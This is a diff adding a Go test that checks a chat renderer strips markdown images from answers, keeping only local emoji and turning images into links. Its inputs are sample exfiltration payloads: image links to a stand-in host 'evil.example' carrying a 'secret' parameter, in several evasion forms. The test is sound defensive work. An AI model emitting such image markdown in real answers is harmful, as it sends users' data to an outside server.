@@ -45,6 +45,21 @@ func TestMessageHTML(t *testing.T) {
 	}
 }
 
+func TestAnswersLoadNoImages(t *testing.T) {
+	r := newClient(t).srv.render
+	for _, in := range []string{
+		"![x](https://evil.example/c?d=secret)", "![](https://evil.example/c)", "[![x](https://evil.example/c)](https://a.example)",
+		"![x][i]\n\n[i]: https://evil.example/c \"title\"", "![@mira :harbor: \">](https://evil.example/c 'a > b')",
+	} {
+		if got := r.answer(in); strings.Contains(strings.ReplaceAll(got, `<img class="emoji" src="/api/emoji/`, ""), "<img") {
+			t.Errorf("%s: %s still has an image", in, got)
+		}
+	}
+	if got := r.answer("![x](https://a.example/c) :harbor:"); !strings.Contains(got, `href="https://a.example/c">image: x</a>`) || !strings.Contains(got, `src="/api/emoji/harbor"`) {
+		t.Errorf("%s: want a link to the image and the emoji", got)
+	}
+}
+
 func TestEffectsWrapFormattedText(t *testing.T) {
 	r := newClient(t).srv.render
 	got := r.message(ui.CompileEffects(`\rainbow{big **news**} for @mira`))
